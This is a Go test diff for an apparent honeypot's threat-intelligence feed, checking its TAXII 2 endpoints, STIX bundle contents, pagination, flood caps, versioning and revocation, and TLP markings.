+	if r := do(h, "/taxii2/", append(slices.Clone(bearer), "Accept", "text/html")...); r.Code != 406 {
+		t.Fatalf("text/html: %d", r.Code)
+	}
+	if r := do(h, "/taxii2/feed/collections/", auth...); !strings.Contains(r.Body.String(), coll) || !strings.Contains(r.Body.String(), `"can_write":false`) {
+		t.Fatalf("collections: %s", r.Body)
+	}
+	if r := do(h, "/taxii2/feed/collections/00000000-0000-0000-0000-000000000000/objects/", auth...); r.Code != 404 {
+		t.Fatalf("unknown collection: %d", r.Code)
+	}
+	type env struct {
+		More    bool
+		Next    string
+		Objects []map[string]any
+	}
+	read := func(r *httptest.ResponseRecorder) (e env) {
+		if r.Code != 200 {
+			t.Fatalf("%d %s", r.Code, r.Body)
+		}
+		json.Unmarshal(r.Body.Bytes(), &e)
+		return e
+	}
+	all := read(do(h, root+"objects/", auth...))
+	if len(all.Objects) != len(c.Feed()) || all.More {
+		t.Fatalf("objects: %d of %d", len(all.Objects), len(c.Feed()))
+	}
+	var paged []string
+	for next := ""; ; {
+		r := do(h, root+"objects/?limit=4&next="+next, auth...)
+		e := read(r)
+		for _, o := range e.Objects {
+			paged = append(paged, o["id"].(string))
+		}
+		if r.Header()["X-TAXII-Date-Added-First"] == nil {
+			t.Fatal("no X-TAXII-Date-Added-First")
+		}
+		if !e.More {
+			break
+		}
+		next = e.Next
+	}
+	if !slices.Equal(paged, ids(c.Feed())) {
+		t.Fatalf("paged %d objects, want %d", len(paged), len(c.Feed()))
+	}
+	if e := read(do(h, root+"objects/?match[type]=indicator,sighting", auth...)); len(e.Objects) != 2*(5+1) { // five addresses, one user agent
+		t.Fatalf("match[type]: %d", len(e.Objects))
+	}
+	id := all.Objects[len(all.Objects)-1]["id"].(string)
+	if e := read(do(h, root+"objects/?match[id]="+id, auth...)); len(e.Objects) != 1 {
+		t.Fatalf("match[id]: %d", len(e.Objects))
+	}
+	if e := read(do(h, root+"objects/"+id+"/", auth...)); len(e.Objects) != 1 || e.Objects[0]["id"] != id {
+		t.Fatalf("get object: %v", e.Objects)
+	}
+	if r := do(h, root+"objects/indicator--00000000-0000-5000-8000-000000000000/", auth...); r.Code != 404 {
+		t.Fatalf("unknown object: %d", r.Code)
+	}
+	last := do(h, root+"objects/", auth...).Header()["X-TAXII-Date-Added-Last"][0]
+	if e := read(do(h, root+"objects/?added_after="+last, auth...)); len(e.Objects) != 0 {
+		t.Fatalf("added_after the last: %d", len(e.Objects))
+	}
+	if r := do(h, root+"objects/?added_after=yesterday", auth...); r.Code != 400 {
+		t.Fatalf("bad added_after: %d", r.Code)
+	}
+	m := read(do(h, root+"manifest/", auth...))
+	if len(m.Objects) != len(all.Objects) || m.Objects[0]["media_type"] != stixType || m.Objects[0]["version"] == nil {
+		t.Fatalf("manifest: %v", m.Objects)
+	}
+	r := do(h, "/stix/bundle.json", "Authorization", "Bearer "+feedTok)
+	if r.Code != 200 || r.Header().Get("Content-Type") != stixType {
+		t.Fatalf("bundle: %d %q", r.Code, r.Header().Get("Content-Type"))
+	}
+	checkBundle(t, r.Body.Bytes())
+
+	// Without the token the endpoints do not exist.
+	if r := do(s.Admin(admin, "", &up), "/taxii2/", bearer...); r.Code != 404 {
+		t.Fatalf("feed served without its token: %d", r.Code)
+	}
+	// On every tarpit listener, the paths are the fake site's or a 404.
+	for _, lis := range []http.Handler{s, s.Listener("winrm"), s.Listener("k8s-api"), s.Listener("kubelet")} {
+		for _, p := range []string{"/taxii2/", root + "objects/", "/stix/bundle.json"} {
+			r := do(lis, p, auth...)
+			if b := r.Body.String(); r.Code == 200 && !strings.Contains(r.Header().Get("Content-Type"), "text/html") ||
+				strings.Contains(b, "api_roots") || strings.Contains(b, "indicator--") || strings.Contains(r.Header().Get("Content-Type"), "taxii") {
+				t.Fatalf("%s on a tarpit listener: %d %q %.200s", p, r.Code, r.Header().Get("Content-Type"), b)
+			}
+		}
+	}
+}
+
+// One flooding client cannot crowd out the rest: its network's share of each kind is bounded, the
+// adversary records it leaves behind go before the ones observables name, and kinds have their own caps.
+func TestFeedFlood(t *testing.T) {
+	c, _ := LoadIOCs("", nil)
+	tr := NewTracker(DefaultBudget, nil)
+	tr.IOC = c
+	victim, _ := tr.Resolve(nil, "fp|11.50.0.2")
+	c.See("ip", "11.50.0.2", "ssh", victim.ID, "11.50.0.2", "login", "")
+	c.See("ssh", "SSH-2.0-Go", "ssh", victim.ID, "11.50.0.2", "login", "")
+	c.See("ua", "Go-http-client/1.1", "http", victim.ID, "11.50.0.2", "", "")
+	for i := range 3000 { // a new user agent per request: a new adversary each time, as the tracker sees it
+		a, _ := tr.Resolve(nil, fmt.Sprintf("ua:junk-%d|11.60.0.1", i))
+		tr.Advance(a, 1)
+		c.See("ip", "11.60.0.1", "http", a.ID, "11.60.0.1", "", "")
+		c.See("ua", fmt.Sprintf("junk-%d %s", i, strings.Repeat("x", 900)), "http", a.ID, "11.60.0.1", "", "")
+	}
+	if n := c.n["ua\x0011.60.0.0/24"]; n != iocCaps["ua"][1] {
+		t.Fatalf("one network added %d user agents", n)
+	}
+	for i := range advMax {
+		c.stage(fmt.Sprint("flood", i), 1) // adversaries no observable names
+	}
+	if len(c.adv) > advMax || c.adv[victim.ID] == nil || c.obs["ua\x00Go-http-client/1.1"] == nil || c.obs["ssh\x00SSH-2.0-Go"] == nil {
+		t.Fatalf("the flood evicted the victim: %d adversaries", len(c.adv))
+	}
+	if !slices.ContainsFunc(c.Feed(), func(f feedObj) bool { return strings.Contains(string(f.raw), "Go-http-client/1.1") }) {
+		t.Fatal("the victim's user agent left the feed")
+	}
+}
+
+// Changing the settings every object shows makes a new version of each; an object that leaves the
+// feed is sent again revoked, and a later report of the same value gets a new ID.
+func TestFeedVersions(t *testing.T) {
+	c, _ := LoadIOCs("", nil)
+	clock := time.Date(2026, 12, 1, 0, 0, 0, 0, time.UTC)
+	c.now, c.created = func() time.Time { return clock }, clock
+	tr := NewTracker(DefaultBudget, nil)
+	tr.IOC = c
+	a, _ := tr.Resolve(nil, "fp|11.5.5.5")
+	b, _ := tr.Resolve(nil, "fp|11.6.6.6")
+	c.See("ip", "11.5.5.5", "smb", a.ID, "11.5.5.5", "login", "")
+	c.See("ip", "11.6.6.6", "smb", b.ID, "11.6.6.6", "login", "")
+	c.See("file", strings.Repeat("ab", 32), "drop", b.ID, "", "payload", "elf x86-64")
+	byID := func() map[string]map[string]any {
+		out := map[string]map[string]any{}
+		for _, o := range checkBundle(t, must(c.Bundle())) {
+			out[o["id"].(string)] = o
+		}
+		return out
+	}
+	before := byID()
+	for _, o := range before {
+		if o["type"] == "indicator" && o["valid_until"] == nil {
+			t.Fatalf("no valid_until: %v", o["pattern"])
+		}
+	}
+	clock = clock.Add(time.Hour)
+	c.SetTLP("red")
+	after := byID()
+	for id, o := range after {
+		if v, ok := o["modified"].(string); ok && v != stixTime(clock) && o["revoked"] == nil {
+			t.Errorf("%s: modified %s after the TLP changed at %s", id, v, stixTime(clock))
+		}
+		if added := addedOf(c, id); added.Before(clock) {
+			t.Errorf("%s: date_added %s", id, stixTime(added))
+		}
+	}
+	// An ignored address leaves the feed revoked; the merged-away adversary's grouping too.
+	ipInd := func(v string) (ids []string) {
+		for id, o := range byID() {
+			if o["pattern"] == "[ipv4-addr:value = '"+v+"']" {
+				ids = append(ids, id)
+			}
+		}
+		return ids
+	}
+	old := ipInd("11.5.5.5")
+	clock = clock.Add(time.Hour)
+	c.SetIgnore("11.5.5.5")
+	tr.merge(a, b)
+	now := byID()
+	if len(old) != 1 || now[old[0]]["revoked"] != true || now[old[0]]["modified"] != stixTime(clock) {
+		t.Fatalf("ignored address: %v", now[old[0]])
+	}
+	revoked := map[string]int{}
+	for _, o := range now {
+		if o["revoked"] == true {
+			revoked[o["type"].(string)]++
+		} else if o["type"] == "grouping" && o["modified"] != stixTime(clock) { // its members changed
+			t.Errorf("grouping modified %v", o["modified"])
+		}
+	}
+	if revoked["indicator"] != 1 || revoked["sighting"] != 1 || revoked["grouping"] != 1 { // b's, merged into a
+		t.Fatalf("revoked: %v", revoked)
+	}
+	c.Ignore = nil // reported again: a new indicator, the revoked one stays revoked
+	clock = clock.Add(time.Hour)
+	c.See("ip", "11.5.5.5", "smb", a.ID, "11.5.5.5", "login", "")
+	if ids := ipInd("11.5.5.5"); len(ids) != 2 || !slices.Contains(ids, old[0]) || byID()[old[0]]["revoked"] != true {
+		t.Fatalf("reported again: %v", ids)
+	}
+}
+
+func addedOf(c *IOCs, id string) time.Time {
+	for _, f := range c.Feed() {
+		if f.id() == id {
+			return f.added
+		}
+	}
+	return time.Time{}
+}
+
+// A run is reported when its bytes were dropped or it is a profiled tool, never a host's own script
+// run where it lies.
+func TestFeedRuns(t *testing.T) {
+	s := feedServer(t, "")
+	a, _ := s.T.Resolve(nil, "fp|11.7.7.7")
+	world, dropped := strings.Repeat("1", 64), strings.Repeat("2", 64)
+	s.payloads(a, "bwp-db01", "linux", nil, []shell.ProgRun{{Path: "/opt/x.py", SHA256: world}})
+	s.payloads(a, "bwp-db01", "linux", map[string]shell.Change{"/tmp/y.py": {Data: "#!/usr/bin/python3\n", Exe: &shell.Exe{Kind: "script"}}}, nil)
+	h := sha256.Sum256([]byte("#!/usr/bin/python3\n"))
+	dropped = hex.EncodeToString(h[:])
+	s.payloads(a, "bwp-db01", "linux", nil, []shell.ProgRun{{Path: "/tmp/y.py", SHA256: dropped}, {Path: "", SHA256: strings.Repeat("3", 64), Tool: "linpeas"}})
+	c := s.T.IOC
+	if c.obs["file\x00"+world] != nil || !slices.Contains(c.obs["file\x00"+dropped].Services, "run") || c.obs["file\x00"+strings.Repeat("3", 64)] == nil {
+		t.Fatalf("runs: %v", slices.Collect(maps.Keys(c.obs)))
+	}
+}
+
+// The feed is TLP:WHITE unless the operator says otherwise; clear is the same marking under its TLP 2.0 name.
+func TestFeedTLPDefaultWhite(t *testing.T) {
+	c, err := LoadIOCs("", nil)
+	if err != nil {
+		t.Fatal(err)
+	}
+	b := string(must(c.Bundle()))
+	if !strings.Contains(b, "marking-definition--613f2e26-407d-48c7-9eca-b8e91df99dc9") || !strings.Contains(b, `"TLP:WHITE"`) {
+		t.Fatalf("default marking is not TLP:WHITE: %.400s", b)
+	}
+	if err := c.SetTLP("CLEAR"); err != nil || c.TLP != "white" {
+		t.Fatalf("clear: %v %q", err, c.TLP)
+	}
+	if c.SetTLP("purple") == nil {
+		t.Fatal("an unknown TLP was accepted")
+	}
+}
